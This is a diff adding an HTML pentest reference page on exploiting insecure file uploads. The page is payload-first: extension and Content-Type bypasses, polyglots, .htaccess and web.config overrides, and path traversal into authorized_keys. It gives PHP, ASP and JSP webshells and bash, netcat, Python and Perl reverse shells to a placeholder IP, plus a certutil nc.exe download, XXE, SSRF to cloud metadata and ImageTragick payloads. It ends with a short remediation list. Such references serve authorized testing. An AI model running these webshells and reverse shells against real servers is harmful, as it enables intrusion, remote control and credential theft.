@@ -1,0 +1,557 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>File Upload — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#ff6a4d; --accent-d:#c6442b; --amber:#e0a54a; --blue:#6cb6ff;
+  --active:#2a1210; --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#c6442b; --accent-d:#c6442b; --amber:#b5771a; --blue:#1769c0;
+  --active:#f6e3dd;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:var(--active);color:var(--accent);border-left-color:var(--accent)}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.c-cmt{color:var(--muted)}
+.c-hi{color:var(--accent);font-weight:700}
+.c-ok{color:var(--amber);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#1a0b07;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">File<span>Upload</span></div>
+  <span class="tag">Upload → RCE reference · payloads</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>File Upload — Reference</h1>
+    <div class="sub">Validation bypass · webshell → RCE · non-RCE attacks</div>
+    <div class="meta">Aleix Pascual · 2026-11-21</div>
+  </div>
+  <div id="content">
+<p>A practical, payload-first reference for exploiting <strong>insecure file uploads</strong>: how to defeat each
+validation layer, land an executable file, locate it and turn it into a shell, plus the attacks that pay
+off even when code execution isn't on the table (XSS, XXE, SSRF, path traversal, parser abuse). Use only
+on systems you are authorized to test.</p>
+
+<h1 id="workflow">Workflow</h1>
+<p>Every upload bug follows the same spine; only the bypass changes:</p>
+<ol>
+<li><strong>Find the upload</strong> and capture the raw request in Burp (it's <code>multipart/form-data</code>).</li>
+<li><strong>Map the validation</strong>: is it checking the extension, the <code>Content-Type</code>, the magic bytes, the size/name — and client-side or server-side?</li>
+<li><strong>Bypass</strong> the check(s) and upload something that executes (or that abuses a parser).</li>
+<li><strong>Locate</strong> where the file landed (the response often tells you; otherwise fuzz).</li>
+<li><strong>Trigger</strong> it: request it directly, or reach it through an LFI/include.</li>
+<li><strong>Escalate</strong>: webshell → interactive reverse shell.</li>
+</ol>
+<blockquote>
+<p><strong>Upload = RCE directo.</strong> If you can drop an executable file <em>and reach it</em>, you usually have a
+shell. The whole game is beating the validation and knowing where the file ends up. When execution is
+blocked, pivot to the non-RCE attacks lower down — a "harmless" image upload can still be XSS, XXE or SSRF.</p>
+</blockquote>
+
+<h1 id="what-the-server-checks">What the server checks</h1>
+<p>Knowing exactly what is validated tells you exactly what to bypass. From weakest to strongest:</p>
+<table>
+<thead><tr><th>#</th><th>Check</th><th>What it looks at</th><th>How solid</th></tr></thead>
+<tbody>
+<tr><td>0</td><td>Client-side (JS)</td><td>Extension/type in the browser before sending</td><td>Useless — intercept in Burp and change the body after the JS ran</td></tr>
+<tr><td>1</td><td>Extension</td><td>The string after the last <code>.</code> (allow/deny list)</td><td>The most common filter and the easiest to bypass</td></tr>
+<tr><td>2</td><td>Content-Type</td><td>The <code>Content-Type</code> header the client declares</td><td>Trivial to forge — the client controls it</td></tr>
+<tr><td>3</td><td>Magic bytes</td><td>The first real bytes / signature of the file</td><td>Stronger, but polyglots still pass it</td></tr>
+<tr><td>4</td><td>Size &amp; name</td><td>Max size, sanitised filename</td><td>Rarely the only filter; size stops DoS, not RCE; names leak path traversal</td></tr>
+</tbody>
+</table>
+<p>Real apps usually stack two or three of these. Identify each one, then combine the matching bypasses
+(e.g. a polyglot that is a valid image <em>and</em> carries a PHP payload <em>and</em> is named <code>shell.php.jpg</code>).</p>
+
+<h1 id="extension-bypass">Extension bypass</h1>
+<p>Blacklists lose because they forget variants; whitelists lose to double extensions and parsing quirks.
+First, the executable extensions worth trying per stack:</p>
+<pre><code><span class="c-cmt"># PHP (any of these may execute depending on config)</span>
+.php .php2 .php3 .php4 .php5 .php7 .phps .pht .phtm .phtml .phar .pgif .inc .hphp .ctp .module .shtml
+
+<span class="c-cmt"># ASP / IIS</span>
+.asp .aspx .config .ashx .asmx .aspq .axd .cshtm .cshtml .rem .soap .vbhtm .vbhtml .asa .cer .shtml
+
+<span class="c-cmt"># JSP (Java)</span>
+.jsp .jspx .jsw .jsv .jspf .wss .do .action
+
+<span class="c-cmt"># Others</span>
+ColdFusion: .cfm .cfml .cfc .dbm    Perl: .pl .pm .cgi .lib    Node: .js .json .node
+Abusable-but-not-RCE: .svg .html .xml .csv .zip .avi .gif</code></pre>
+
+<h2 id="ext-tricks">Parsing tricks</h2>
+<pre><code><span class="c-cmt"># Case variation (filter only matches lowercase)</span>
+shell.pHp   shell.PhP5   shell.pHtml   shell.PHAR
+
+<span class="c-cmt"># Double extension — valid one first (Apache mod misconfig: runs the .php)</span>
+shell.php.jpg          <span class="c-cmt"># blacklist on last ext misses it</span>
+shell.jpg.php          <span class="c-cmt"># whitelist on first ext misses it</span>
+shell.php.png.jpg      <span class="c-cmt"># extra layers</span>
+
+<span class="c-cmt"># Trailing characters (stripped/ignored by some components, kept by others)</span>
+shell.php.            shell.php...          shell.php%20
+shell.php%0a          shell.php%0d%0a       shell.php/            shell.php\
+shell.php%00.jpg      <span class="c-cmt"># classic null byte (old PHP / libs that use C strings)</span>
+shell.asp;.jpg        <span class="c-cmt"># semicolon trick (IIS)</span>
+
+<span class="c-cmt"># URL-encode / double-encode the dot</span>
+shell%2Ephp           shell%252Ephp
+
+<span class="c-cmt"># Non-recursive strip: server removes ".php" once -> result is ".php"</span>
+shell.p.phphp   ->   shell.php
+shell.pphphp    ->   shell.php
+
+<span class="c-cmt"># Multibyte unicode that normalises to a dot (0x2E)</span>
+%c0%2e  %c4%ae  %c0%ae
+
+<span class="c-cmt"># Right-to-left override: disguises the real extension visually</span>
+shell%E2%80%AEgpj.php
+
+<span class="c-cmt"># Windows / IIS filesystem quirks</span>
+shell.asp::$DATA            <span class="c-cmt"># NTFS alternate data stream, keeps content</span>
+shell.asax:.jpg            <span class="c-cmt"># ADS, drops a zero-byte forbidden file</span>
+shell.php................   <span class="c-cmt"># trailing dots dropped on Windows</span>
+AAAA...(232)...AAAA.php.gif <span class="c-cmt"># length truncation chops the trailing .gif</span></code></pre>
+<h2 id="ext-fuzzing">Fuzzing the extension (blacklist)</h2>
+<p>When the manual list dries up, let a wordlist do the work. A compact one that works well is
+PayloadsAllTheThings' <code>Upload Insecure Files/Extension PHP/extensions.lst</code> — 22 entries covering
+every PHP variant plus double-extension and null-byte forms, dot already included:</p>
+<pre><code>.jpeg.php  .jpg.php  .png.php                 <span class="c-cmt"># double extension (image first)</span>
+.php .php3 .php4 .php5 .php7 .php8            <span class="c-cmt"># PHP version variants</span>
+.pht .phar .phpt .pgif .phtml .phtm .inc     <span class="c-cmt"># less-common handlers</span>
+.php%00.gif .php\x00.gif .php%00.png          <span class="c-cmt"># null-byte forms (+ .jpg / \x00 variants)</span></code></pre>
+<p>Drive it from <strong>Burp Intruder</strong> or <strong>ffuf</strong>. The filename carries the payload position; keep a
+forged <code>Content-Type</code> and real magic bytes in the same request so a second filter doesn't hide which
+extensions actually slip through.</p>
+<pre><code><span class="c-cmt"># ffuf -- save the multipart upload from Burp as upload.req and put the</span>
+<span class="c-cmt">#         keyword in the filename:  filename="shellFUZZ"   (the list already has the dot)</span>
+ffuf -request upload.req -request-proto http -w extensions.lst \
+     -mc all -fr 'not allowed|invalid|forbidden'     <span class="c-cmt"># hide the rejection, keep what passed</span>
+
+<span class="c-cmt"># Burp Intruder</span>
+<span class="c-cmt"># 1) send the upload POST to Intruder</span>
+<span class="c-cmt"># 2) Sniper, one position on the extension:  filename="shell</span>§.php§<span class="c-cmt">"</span>
+<span class="c-cmt"># 3) Payloads -> Simple list -> load extensions.lst</span>
+<span class="c-cmt"># 4) sort by status / length; the outlier is the accepted extension</span></code></pre>
+<blockquote>
+<p><strong>Accepted ≠ executes.</strong> A <code>200</code> only means the upload passed the filter. Confirm by requesting
+the stored file and checking the webshell runs; if the path isn't in the response, fuzz for it
+(<code>ffuf -u https://target/uploads/FUZZ</code>). For raw byte / unicode tricks, also fuzz every
+<code>0x00</code>–<code>0xff</code> and the unicode dots between the name and the extension.</p>
+</blockquote>
+
+<h1 id="content-type-bypass">Content-Type bypass</h1>
+<p>If the server trusts the per-part <code>Content-Type</code> header, you just lie about it — the browser sets it,
+so you control it.</p>
+<pre><code><span class="c-cmt"># In Burp: keep the PHP body, change the part's Content-Type to an allowed type</span>
+Content-Disposition: form-data; name="file"; filename="shell.php"
+Content-Type: image/png            <span class="c-hi"># was application/x-php</span>
+
+<span class="c-cmt"># Same thing with curl (use --form-string for untrusted values)</span>
+curl -F 'file=@shell.php;type=image/png' https://target/upload
+
+<span class="c-cmt"># Types worth trying</span>
+image/png   image/jpeg   image/gif   text/plain   application/octet-stream
+
+<span class="c-cmt"># Some filters only read the first matching header -> send it twice</span>
+Content-Type: application/x-php
+Content-Type: image/png</code></pre>
+
+<h1 id="magic-bytes">Magic bytes &amp; polyglots</h1>
+<p>A stronger check reads the real leading bytes (the signature). You pass it by prepending a valid header
+to your payload, or by hiding code inside genuine image metadata.</p>
+<table>
+<thead><tr><th>Format</th><th>Magic bytes (hex)</th><th>ASCII</th></tr></thead>
+<tbody>
+<tr><td>JPEG</td><td><code>FF D8 FF</code></td><td>—</td></tr>
+<tr><td>PNG</td><td><code>89 50 4E 47 0D 0A 1A 0A</code></td><td><code>.PNG....</code></td></tr>
+<tr><td>GIF</td><td><code>47 49 46 38 39 61</code></td><td><code>GIF89a</code></td></tr>
+<tr><td>PDF</td><td><code>25 50 44 46 2D</code></td><td><code>%PDF-</code></td></tr>
+<tr><td>ZIP/JAR</td><td><code>50 4B 03 04</code></td><td><code>PK..</code></td></tr>
+</tbody>
+</table>
+<pre><code><span class="c-cmt"># Fake header + payload: the signature check passes, the PHP still runs</span>
+GIF89a;
+&lt;?php system($_GET['cmd']); ?&gt;
+
+<span class="c-cmt"># Append PHP to a real image (keeps a valid picture in front)</span>
+echo '&lt;?php system($_REQUEST["cmd"]); ?&gt;' &gt;&gt; real.png     <span class="c-cmt"># upload as real.php / real.png.php</span>
+
+<span class="c-cmt"># Hide the shell in EXIF metadata with exiftool (survives "it's a real jpg" checks)</span>
+exiftool -Comment='&lt;?php system($_REQUEST["cmd"]); __halt_compiler();' real.jpg
+<span class="c-cmt"># then rename/serve so it's parsed as PHP, or pull it through an LFI</span></code></pre>
+<blockquote>
+<p><strong>Surviving re-compression.</strong> If the server resizes/re-encodes the image (GD
+<code>imagecopyresized</code>/<code>imagecopyresampled</code>, ImageMagick <code>thumbnailImage</code>), a naive appended payload is
+destroyed. Use "bulletproof" generators that place the payload in a PNG <code>PLTE</code>/<code>IDAT</code>/<code>tEXt</code> chunk
+(or the equivalent JPG/GIF trick) so it survives the transform. A <strong>GIFAR</strong> (GIF + RAR/JAR) and other
+polyglots work the same way — one file, two valid formats.</p>
+</blockquote>
+
+<h1 id="config-override">Override the server config</h1>
+<p>When the basic filter holds, upload a <em>config</em> file that changes how the server interprets other files.
+Only works if config files can be uploaded and aren't blocked from direct access.</p>
+<h2 id="htaccess">Apache — .htaccess</h2>
+<pre><code><span class="c-cmt"># Make Apache treat an allowed extension as PHP, then upload shell.jpg</span>
+AddType application/x-httpd-php .jpg
+<span class="c-cmt"># or</span>
+AddHandler application/x-httpd-php .jpg
+<span class="c-cmt"># or scope it to one file</span>
+&lt;FilesMatch "shell\.jpg"&gt;
+  SetHandler application/x-httpd-php
+&lt;/FilesMatch&gt;</code></pre>
+<h2 id="webconfig">IIS — web.config</h2>
+<pre><code>&lt;?xml version="1.0" encoding="UTF-8"?&gt;
+&lt;configuration&gt;
+  &lt;system.webServer&gt;
+    &lt;handlers accessPolicy="Read, Script, Write"&gt;
+      &lt;add name="cfg" path="*.config" verb="*" modules="IsapiModule"
+           scriptProcessor="%windir%\system32\inetsrv\asp.dll"
+           resourceType="Unspecified" requiredAccess="Write" preCondition="bitness64" /&gt;
+    &lt;/handlers&gt;
+    &lt;security&gt;&lt;requestFiltering&gt;
+      &lt;fileExtensions&gt;&lt;remove fileExtension=".config" /&gt;&lt;/fileExtensions&gt;
+      &lt;hiddenSegments&gt;&lt;remove segment="web.config" /&gt;&lt;/hiddenSegments&gt;
+    &lt;/requestFiltering&gt;&lt;/security&gt;
+  &lt;/system.webServer&gt;
+&lt;/configuration&gt;
+&lt;!-- classic ASP below runs when web.config itself is requested --&gt;
+&lt;% Response.write("-"&amp;"->")
+   Set s = Server.CreateObject("WScript.Shell")
+   Response.write(s.exec("cmd /c whoami").StdOut.Readall())
+   Response.write("&lt;!-"&amp;"-") %&gt;</code></pre>
+<h2 id="other-config">uWSGI, Jetty &amp; dependency files</h2>
+<pre><code><span class="c-cmt"># uwsgi.ini -- the @ magic operator runs when the config is (re)parsed</span>
+[uwsgi]
+foo = @(exec://whoami)        <span class="c-cmt"># exec a command</span>
+bar = @(/etc/passwd)          <span class="c-cmt"># read a file</span>
+
+<span class="c-cmt"># Jetty: an XML into $JETTY_BASE/webapps/ is auto-processed -> RCE</span>
+<span class="c-cmt"># Python: a .pth file in site-packages runs code at interpreter start</span>
+<span class="c-cmt"># Overwrite package.json / composer.json script hooks if they get executed</span></code></pre>
+
+<h1 id="path-traversal-filename">Path traversal in the filename</h1>
+<p>If the filename isn't sanitised, <code>../</code> lets you choose where the file lands — escape the upload dir,
+drop into the webroot, or overwrite a file that already runs.</p>
+<pre><code>filename = ../../../../var/www/html/shell.php
+filename = ../../../../home/user/.ssh/authorized_keys     <span class="c-cmt"># your pubkey -> SSH in</span>
+filename = ../../app/config/boot.php                      <span class="c-cmt"># overwrite an app startup file</span>
+
+<span class="c-cmt"># Same-name overwrite: upload over an existing file to replace it</span>
+<span class="c-cmt"># ZIP route (zip slip): archive entries carry the traversal, extracted blindly</span>
+entry name: ../../../../var/www/html/shell.php   <span class="c-cmt"># automate with evilarc</span>
+<span class="c-cmt"># ZIP symlink: a symlink inside the zip points at /etc/passwd or /flag,</span>
+<span class="c-cmt"># then you read the "decompressed" link</span></code></pre>
+
+<h1 id="locate-and-trigger">Locate the file &amp; trigger it</h1>
+<p>Dropping the shell is half the job; <strong>finding where it landed</strong> is the other half.</p>
+<pre><code><span class="c-cmt"># Typical destinations</span>
+/uploads/   /files/   /images/   /media/   /tmp/   /static/   /u/&lt;id&gt;/
+
+<span class="c-cmt"># The upload response often returns the URL/path -> read it carefully</span>
+<span class="c-cmt"># If not, fuzz for the file (try original name, hashed name, timestamp)</span>
+ffuf -u https://target/uploads/FUZZ -w names.txt
+
+<span class="c-cmt"># Trigger the webshell</span>
+curl 'https://target/uploads/shell.phtml?cmd=id'
+<span class="c-cmt"># Or reach a non-executable upload via an LFI / include</span>
+curl 'https://target/index.php?page=../../uploads/shell.jpg&amp;cmd=id'</code></pre>
+<blockquote>
+<p>Upload folders are sometimes served as <code>text/plain</code> (source leaks, no execution) or sit on a
+different host behind a load balancer. If the shell won't run where it landed, look for an include/LFI
+sink, a second upload dir that <em>does</em> execute, or the PUT route below.</p>
+</blockquote>
+
+<h1 id="webshells">Webshells</h1>
+<pre><code><span class="c-cmt"># PHP -- minimal</span>
+&lt;?php system($_GET['cmd']); ?&gt;
+&lt;?php echo shell_exec($_GET['cmd']); ?&gt;
+&lt;?php passthru($_REQUEST['cmd']); ?&gt;
+<span class="c-cmt"># PHP -- readable output</span>
+&lt;?php if(isset($_REQUEST['cmd'])){echo "&lt;pre&gt;";system($_REQUEST['cmd']);echo "&lt;/pre&gt;";} ?&gt;
+
+<span class="c-cmt"># ASP (classic)</span>
+&lt;% eval request("cmd") %&gt;
+<span class="c-cmt"># ASPX (.NET)</span>
+&lt;%@ Page Language="C#" %&gt;&lt;% System.Diagnostics.Process p=new System.Diagnostics.Process();
+p.StartInfo.FileName="cmd.exe";p.StartInfo.Arguments="/c "+Request["cmd"];
+p.StartInfo.UseShellExecute=false;p.StartInfo.RedirectStandardOutput=true;p.Start();
+Response.Write(p.StandardOutput.ReadToEnd()); %&gt;
+
+<span class="c-cmt"># JSP (Java)</span>
+&lt;%@ page import="java.io.*" %&gt;&lt;% Process p=Runtime.getRuntime().exec(request.getParameter("cmd"));
+BufferedReader r=new BufferedReader(new InputStreamReader(p.getInputStream()));
+String l;while((l=r.readLine())!=null){out.println(l);} %&gt;</code></pre>
+
+<h1 id="reverse-shells">Reverse shells</h1>
+<p>Once the webshell runs commands, trade it for an interactive shell. Start a listener
+(<code>nc -lvnp 443</code>) and fire one of these as <code>cmd</code>:</p>
+<pre><code><span class="c-cmt"># Bash</span>
+bash -i &gt;&amp; /dev/tcp/IP/443 0&gt;&amp;1
+<span class="c-cmt"># Bash (fd trick, when the above is filtered)</span>
+0&lt;&amp;196;exec 196&lt;&gt;/dev/tcp/IP/443; sh &lt;&amp;196 &gt;&amp;196 2&gt;&amp;196
+<span class="c-cmt"># netcat with -e / without -e</span>
+nc -e /bin/sh IP 443
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2&gt;&amp;1|nc IP 443 &gt;/tmp/f
+<span class="c-cmt"># PHP</span>
+php -r '$s=fsockopen("IP",443);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'
+<span class="c-cmt"># Python3</span>
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("IP",443));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")'
+<span class="c-cmt"># Perl</span>
+perl -e 'use Socket;$i="IP";$p=443;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,"&gt;&amp;S");open(STDOUT,"&gt;&amp;S");open(STDERR,"&gt;&amp;S");exec("/bin/sh -i");};'
+
+<span class="c-cmt"># Upgrade to a proper TTY after the callback</span>
+python3 -c 'import pty;pty.spawn("/bin/bash")'   <span class="c-cmt"># then Ctrl-Z</span>
+stty raw -echo; fg                               <span class="c-cmt"># then Enter, Enter</span>
+export TERM=xterm</code></pre>
+<h2 id="windows-upload">Windows / IIS target</h2>
+<p>On an IIS/Windows box the <code>.aspx</code> shell runs as the app pool user. Stage a static <code>nc.exe</code> and
+execute it in a <strong>separate request</strong> (download, then run):</p>
+<pre><code><span class="c-cmt"># Request 1 -- download only</span>
+certutil -urlcache -split -f http://IP/nc.exe %TEMP%\nc.exe
+<span class="c-cmt"># Request 2 -- execute (listener: nc -lvnp 443 on your box)</span>
+%TEMP%\nc.exe IP 443 -e cmd.exe</code></pre>
+
+<h1 id="put-method">Upload via PUT</h1>
+<p>If WebDAV / PUT is enabled you skip the form entirely. Probe with <code>OPTIONS</code> first.</p>
+<pre><code>OPTIONS / HTTP/1.1            <span class="c-cmt"># look for "Allow: ... PUT"</span>
+
+PUT /uploads/shell.php HTTP/1.1
+Host: target
+Content-Type: application/x-httpd-php
+Content-Length: 32
+
+&lt;?php system($_GET['cmd']); ?&gt;</code></pre>
+
+<h1 id="without-rce">Attacks without RCE</h1>
+<p>Execution blocked? A file upload is still a delivery channel. What each uploadable type buys you:</p>
+<table>
+<thead><tr><th>File</th><th>Possible impact</th></tr></thead>
+<tbody>
+<tr><td>SVG</td><td>Stored XSS, XXE, SSRF (it's XML)</td></tr>
+<tr><td>HTML / JS</td><td>Stored XSS, open redirect</td></tr>
+<tr><td>XML</td><td>XXE</td></tr>
+<tr><td>DOCX / XLSX / PPTX</td><td>XXE (OOXML is zipped XML), SSRF on conversion</td></tr>
+<tr><td>CSV</td><td>CSV / formula injection</td></tr>
+<tr><td>PDF</td><td>SSRF, blind XXE on server-side rendering</td></tr>
+<tr><td>GIF / PNG / JPEG</td><td>Stored XSS (content-sniffing), pixel-flood DoS</td></tr>
+<tr><td>ZIP</td><td>RCE via LFI gadget, zip-slip, zip-bomb DoS</td></tr>
+<tr><td>AVI</td><td>LFI, SSRF</td></tr>
+</tbody>
+</table>
+<h2 id="upload-xss">Stored XSS</h2>
+<p>Works only if the file is served from an origin with access to the app's context (same origin / a
+subdomain that shares it). Watch the <code>Content-Disposition</code> — <code>attachment</code> downloads instead of
+rendering.</p>
+<pre><code><span class="c-cmt"># shell.svg -- served inline, JS runs in the app origin</span>
+&lt;svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/&gt;
+&lt;svg xmlns="http://www.w3.org/2000/svg"&gt;&lt;script&gt;alert(document.domain)&lt;/script&gt;&lt;/svg&gt;
+
+<span class="c-cmt"># Or a plain .html file with your payload. Files sometimes land on another</span>
+<span class="c-cmt"># domain / S3 bucket -> recon where they map before assuming no impact.</span></code></pre>
+<h2 id="upload-xxe">XXE via SVG / OOXML</h2>
+<pre><code><span class="c-cmt"># shell.svg -- read a local file into the rendered image</span>
+&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE svg [&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;]&gt;
+&lt;svg xmlns="http://www.w3.org/2000/svg" width="500" height="80"&gt;
+  &lt;text x="0" y="40"&gt;&amp;xxe;&lt;/text&gt;
+&lt;/svg&gt;
+<span class="c-cmt"># DOCX/XLSX: unzip, inject the same DOCTYPE into one of the XML parts, re-zip</span></code></pre>
+<h2 id="filename-injection">Filename as the payload</h2>
+<p>If the filename is later printed or used in a query/command, the <em>name</em> is the injection point.</p>
+<pre><code>XSS:  "&gt;&lt;img src=x onerror=alert(document.domain)&gt;.png
+      &lt;svg onload=alert(1)&gt;.jpg
+SQLi: file'-- -.jpg        sleep(10)-- -.jpg
+CMD:  ; id;.jpg            $(id).jpg            |id.jpg
+LFI:  ../../../../etc/passwd</code></pre>
+
+<h1 id="processing-exploits">File processing → SSRF / XXE / RCE</h1>
+<p>If the server <em>processes</em> the file (resize, convert, generate a thumbnail/preview, unzip), the
+processor itself becomes the attack surface.</p>
+<pre><code><span class="c-cmt"># Rendering that reaches out = SSRF / XXE. Watch for these libraries:</span>
+SVG      -> ImageMagick, librsvg, Inkscape, browser renderers
+PDF      -> wkhtmltopdf, Puppeteer/headless Chrome, LibreOffice, Apache PDFBox
+HTML     -> headless Chrome, Puppeteer, Selenium, server-side templating
+DOCX/XLSX-> LibreOffice, Apache POI, document converters (DTD/XXE)
+Markdown -> Pandoc, markdown-it (auto-linking -> SSRF)
+
+<span class="c-cmt"># SVG SSRF to cloud metadata</span>
+&lt;svg xmlns="http://www.w3.org/2000/svg"&gt;
+  &lt;image href="http://169.254.169.254/latest/meta-data/iam/security-credentials/"/&gt;
+&lt;/svg&gt;
+
+<span class="c-cmt"># ImageMagick "ImageTragick" (CVE-2016-3714) -- upload as .mvg/.svg</span>
+push graphic-context
+viewbox 0 0 640 480
+fill 'url(https://a"|curl IP/`id`)'
+pop graphic-context
+
+<span class="c-cmt"># ImageMagick CVE-2022-44268: crafted PNG -> arbitrary file read.</span>
+<span class="c-cmt"># Server embeds the file into the output PNG; download it and extract:</span>
+identify -verbose out.png        <span class="c-cmt"># the raw profile hex holds the leaked file</span>
+
+<span class="c-cmt"># Processing-time angles to check</span>
+<span class="c-cmt"># - Race condition: can you hit the file while it's being processed?</span>
+<span class="c-cmt"># - ZIP being decompressed? -> symlink read / zip-slip / zip-bomb</span></code></pre>
+
+<h1 id="race-conditions">Race conditions</h1>
+<pre><code><span class="c-cmt"># Upload-then-delete: file is live for a moment before AV/validation removes it.</span>
+<span class="c-cmt"># Spam GET requests to the path while uploading to catch that window.</span>
+
+<span class="c-cmt"># URL-based upload to a temp dir named with a weak function (PHP uniqid())</span>
+<span class="c-cmt"># -> predictable, brute-forceable path.</span>
+
+<span class="c-cmt"># Widen the window: put the payload at the START of a large file, pad the rest,</span>
+<span class="c-cmt"># so processing takes longer and the file lingers.</span></code></pre>
+
+<h1 id="testing-checklist">Testing checklist</h1>
+<ul>
+<li>Intercept the upload; confirm whether validation is client- or server-side.</li>
+<li>Try each extension-bypass class (case, double, trailing, null, unicode, ADS).</li>
+<li>Forge <code>Content-Type</code>; try the double-header trick.</li>
+<li>Add real magic bytes / build a polyglot; test if the image gets re-encoded.</li>
+<li>Attempt a config upload (<code>.htaccess</code> / <code>web.config</code> / <code>uwsgi.ini</code>).</li>
+<li>Put <code>../</code> in the filename; try a same-name overwrite.</li>
+<li>Find where files land (response URL, then fuzz); check if they execute.</li>
+<li>Upload an <strong>EICAR</strong> string to detect antivirus; test a size limit for DoS.</li>
+<li>Try duplicate simultaneous uploads and names <code>.</code>, <code>..</code>, <code>…</code> for weird handling.</li>
+<li>No RCE? Pivot: SVG/HTML XSS, SVG/OOXML XXE, rendering SSRF, filename injection.</li>
+</ul>
+
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li><strong>Allowlist</strong> extensions and validate the real content type / magic bytes — never a blacklist.</li>
+<li><strong>Rename</strong> uploads to a random server-generated name; drop the user-supplied name entirely.</li>
+<li><strong>Store outside the webroot</strong> (or on a separate, no-exec, cookieless domain) and serve via a handler, never by direct path.</li>
